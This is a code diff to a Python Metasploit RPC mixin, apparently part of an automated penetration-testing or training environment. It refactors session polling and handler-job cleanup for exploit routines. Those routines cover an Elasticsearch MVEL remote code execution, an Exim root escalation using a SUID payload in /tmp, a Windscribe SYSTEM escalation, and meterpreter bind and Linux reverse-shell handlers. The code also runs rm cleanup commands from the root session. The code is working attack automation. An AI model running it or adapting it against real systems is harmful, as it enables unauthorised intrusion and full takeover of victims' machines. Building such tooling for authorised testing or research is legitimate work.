@@ -9,6 +9,8 @@ and ``logger`` the stubs below declare for the type checker.
 import re
 import time
 import uuid
+from collections.abc import Callable, Iterator
+from contextlib import contextmanager
 from typing import TYPE_CHECKING, Any
 
 
@@ -77,6 +79,80 @@ class MsfModuleMixin:
         time.sleep(15)
         return self._run_bind_handler(rhost, 'windows/meterpreter/bind_tcp', 4444)
 
+    def _wait_for_new_session(
+        self,
+        sessions_before: set[str],
+        *,
+        match: Callable[[dict[str, Any]], bool] | None = None,
+        confirm: Callable[[str], bool] | None = None,
+        attempts: int = 18,
+        delay: int = 5,
+    ) -> tuple[str | None, str | None]:
+        """Poll ``session.list`` for a session that opened after ``sessions_before``.
+
+        The Metasploit RPC API exposes no push or subscription for sessions
+        (``session.list`` is the only enumeration method and takes no change
+        cursor), so a session that arrives asynchronously at a background handler
+        can only be noticed by diffing the list on a timer. This is the shared
+        "fake callback" the reverse/handler-based exploits build on.
+
+        ``match`` filters the newly-seen sessions by their info dict (e.g. by host);
+        ``confirm`` is the authoritative per-session check (e.g. a ``whoami``). The
+        newest candidate that passes ``confirm`` is returned as the first element;
+        the newest ``match`` is returned as the second (a fallback for when the host
+        fields are blank right after an escalation but ``confirm`` never succeeds).
+        With no ``confirm`` the newest match is itself the confirmed result. Returns
+        ``(confirmed, fallback)`` and stops as soon as a confirmed session is found.
+        """
+        fallback: str | None = None
+        for _ in range(attempts):
+            time.sleep(delay)
+            # One snapshot per poll: reading get_sessions() repeatedly while
+            # filtering races a session closing mid-poll, which turned a dict
+            # index into a KeyError and crashed the caller.
+            sessions = self.get_sessions()
+            new_ids = set(sessions.keys()) - sessions_before
+            if match is not None:
+                matched = [s for s in new_ids if match(sessions.get(s, {}))]
+            else:
+                matched = list(new_ids)
+            if confirm is None:
+                if matched:
+                    newest = str(sorted(matched, key=int)[-1])
+                    return newest, newest
+                continue
+            # Prefer a host match, but probe every new session: the host fields can
+            # be blank right after a successful escalation, so confirm() decides.
+            if matched:
+                fallback = str(sorted(matched, key=int)[-1])
+            pool = matched or sorted(new_ids, key=int)
+            for cand in sorted(pool, key=int, reverse=True):
+                if confirm(cand):
+                    return str(cand), fallback
+        return None, fallback
+
+    @contextmanager
+    def _handler_jobs_cleanup(self) -> Iterator[None]:
+        """Stop any Metasploit jobs created within the ``with`` block on exit.
+
+        Reverse/bind handlers run as background jobs (configured explicitly on
+        ``multi/handler`` or spun up by a local exploit module). Diffing
+        ``jobs.list`` around the block and stopping only the jobs it added keeps
+        handlers from accumulating across episodes, without touching unrelated jobs
+        such as the payload-serving HTTP job or another host's handler. Stopping a
+        handler job tears down its listener but leaves the sessions it already
+        opened intact.
+        """
+        jobs_before = set(self.client.jobs.list.keys())
+        try:
+            yield
+        finally:
+            for jid in set(self.client.jobs.list.keys()) - jobs_before:
+                try:
+                    self.client.jobs.stop(jid)
+                except Exception:
+                    self.logger.debug('failed to stop handler job %s', jid, exc_info=True)
+
     def _run_bind_handler(self, rhost: str, payload_name: str, lport: int, retries: int = 18, delay: int = 5) -> str | None:
         """Attach a bind handler as a background job and return the new session id.
 
@@ -85,21 +161,20 @@ class MsfModuleMixin:
         poll the session list for the session it opens on ``rhost``.
         """
         sessions_before = set(self.get_sessions().keys())
-        handler = self.client.modules.use('exploit', 'multi/handler')
-        payload = self.client.modules.use('payload', payload_name)
-        payload['RHOST'] = rhost
-        payload['LPORT'] = lport
-        handler.execute(payload=payload)
+        with self._handler_jobs_cleanup():
+            handler = self.client.modules.use('exploit', 'multi/handler')
+            payload = self.client.modules.use('payload', payload_name)
+            payload['RHOST'] = rhost
+            payload['LPORT'] = lport
+            handler.execute(payload=payload)
 
-        for _ in range(retries):
-            time.sleep(delay)
-            new_sessions = set(self.get_sessions().keys()) - sessions_before
-            on_host = [s for s in new_sessions
-                       if self.get_sessions()[s].get('session_host') == rhost
-                       or self.get_sessions()[s].get('target_host') == rhost]
-            if on_host:
-                return str(sorted(on_host, key=int)[-1])
-        return None
+            confirmed, _ = self._wait_for_new_session(
+                sessions_before,
+                match=lambda s: s.get('session_host') == rhost or s.get('target_host') == rhost,
+                attempts=retries,
+                delay=delay,
+            )
+            return confirmed
 
 
     def exploit_elasticsearch_script_mvel_rce(self, rhost: str) -> str | None:
@@ -185,38 +260,38 @@ class MsfModuleMixin:
             return None
 
         sessions_before = set(self.get_sessions().keys())
-        handler = self.client.modules.use('exploit', 'multi/handler')
-        payload = self.client.modules.use('payload', 'linux/x64/shell_reverse_tcp')
-        payload['LHOST'] = self.lhost
-        payload['LPORT'] = lport
-        handler.execute(payload=payload)
+        with self._handler_jobs_cleanup():
+            handler = self.client.modules.use('exploit', 'multi/handler')
+            payload = self.client.modules.use('payload', 'linux/x64/shell_reverse_tcp')
+            payload['LHOST'] = self.lhost
+            payload['LPORT'] = lport
+            handler.execute(payload=payload)
 
-        self.run_shell_command(session_id, '{path} & echo running'.format(path=payload_path))
+            self.run_shell_command(session_id, '{path} & echo running'.format(path=payload_path))
 
-        for _ in range(18):
-            time.sleep(5)
-            new_sessions = set(self.get_sessions().keys()) - sessions_before
-            on_host = [s for s in new_sessions
-                       if self.get_sessions()[s].get('session_host') == rhost
-                       or self.get_sessions()[s].get('target_host') == rhost]
-            if on_host:
-                root_session = sorted(on_host, key=int)[-1]
-                # Tidy up from the new root session: the payload is now a
-                # root-owned SUID file in sticky /tmp, so only root can unlink
-                # it (the already-running process keeps executing after the
-                # unlink), and flush the delivery queue so stale frozen
-                # messages don't accumulate across episodes.
-                try:
-                    self.run_shell_command(
-                        root_session,
-                        'rm -f {path}; '
-                        'rm -rf /var/spool/exim-cve/input/* /var/spool/exim-cve/msglog/* 2>/dev/null; '
-                        'echo CLEANUP_OK'.format(path=payload_path),
-                    )
-                except Exception as exc:
-                    self.logger.warning('exim: post-exploit cleanup failed: %s', exc)
-                return str(root_session)
-        return None
+            root_session, _ = self._wait_for_new_session(
+                sessions_before,
+                match=lambda s: s.get('session_host') == rhost or s.get('target_host') == rhost,
+                attempts=18,
+                delay=5,
+            )
+
+        if root_session is None:
+            return None
+        # Tidy up from the new root session: the payload is now a root-owned SUID
+        # file in sticky /tmp, so only root can unlink it (the already-running
+        # process keeps executing after the unlink), and flush the delivery queue
+        # so stale frozen messages don't accumulate across episodes.
+        try:
+            self.run_shell_command(
+                root_session,
+                'rm -f {path}; '
+                'rm -rf /var/spool/exim-cve/input/* /var/spool/exim-cve/msglog/* 2>/dev/null; '
+                'echo CLEANUP_OK'.format(path=payload_path),
+            )
+        except Exception as exc:
+            self.logger.warning('exim: post-exploit cleanup failed: %s', exc)
+        return str(root_session)
 
     def _session_is_system(self, session_id: Any) -> bool:
         # Confirm a candidate session is really SYSTEM, independent of the
@@ -253,15 +328,18 @@ class MsfModuleMixin:
         before_sessions = self.get_sessions()
         parent_host = before_sessions.get(str(session_id), {}).get('session_host')
         target_hosts = {host for host in (rhost, parent_host) if host}
-
         sessions_before = set(before_sessions.keys())
-        # Only tidy up the handler jobs this routine creates; leave any other
-        # job (e.g. a payload-serving HTTP job, another host's handler) alone.
-        jobs_before = set(self.client.jobs.list.keys())
+
+        def on_target_host(info: dict[str, Any]) -> bool:
+            return (info.get('session_host') in target_hosts
+                    or info.get('target_host') in target_hosts)
 
         confirmed: str | None = None
         fallback: str | None = None
-        try:
+        # Keep every attempt's reverse handler alive until the whole routine ends
+        # -- a callback arriving after an attempt's poll window still finds a live
+        # listener -- then stop only the jobs this routine created.
+        with self._handler_jobs_cleanup():
             for attempt in range(4):
                 lport = 8182 + attempt
                 output = self.run_module(
@@ -279,37 +357,17 @@ class MsfModuleMixin:
                                 or 'not be exploited' in lowered):
                             self.logger.info('pe_windscribe (attempt %d/4): %s', attempt + 1, line.strip())
 
-                for _ in range(20):
-                    time.sleep(3)
-                    # One snapshot per poll: calling get_sessions() repeatedly in
-                    # the comprehension races a session closing mid-poll, which
-                    # turned a dict index into a KeyError and crashed the routine.
-                    sessions = self.get_sessions()
-                    new_ids = set(sessions.keys()) - sessions_before
-                    host_matched = [s for s in new_ids
-                                    if sessions.get(s, {}).get('session_host') in target_hosts
-                                    or sessions.get(s, {}).get('target_host') in target_hosts]
-                    # Prefer host-matched sessions, but fall back to any new
-                    # session, since the host fields can be blank right after a
-                    # successful escalation; _session_is_system is the real check.
-                    pool = host_matched or sorted(new_ids, key=int)
-                    if host_matched:
-                        fallback = str(sorted(host_matched, key=int)[-1])
-                    for cand in sorted(pool, key=int, reverse=True):
-                        if self._session_is_system(cand):
-                            confirmed = str(cand)
-                            break
-                    if confirmed:
-                        break
+                confirmed, attempt_fallback = self._wait_for_new_session(
+                    sessions_before,
+                    match=on_target_host,
+                    confirm=self._session_is_system,
+                    attempts=20,
+                    delay=3,
+                )
+                fallback = attempt_fallback or fallback
                 if confirmed:
                     break
                 self.logger.info('pe_windscribe produced no confirmed SYSTEM session (attempt %d/4); retrying', attempt + 1)
-        finally:
-            for jid in set(self.client.jobs.list.keys()) - jobs_before:
-                try:
-                    self.client.jobs.stop(jid)
-                except Exception:
-                    self.logger.debug('pe_windscribe: failed to stop handler job %s', jid, exc_info=True)
 
         if confirmed:
             return confirmed
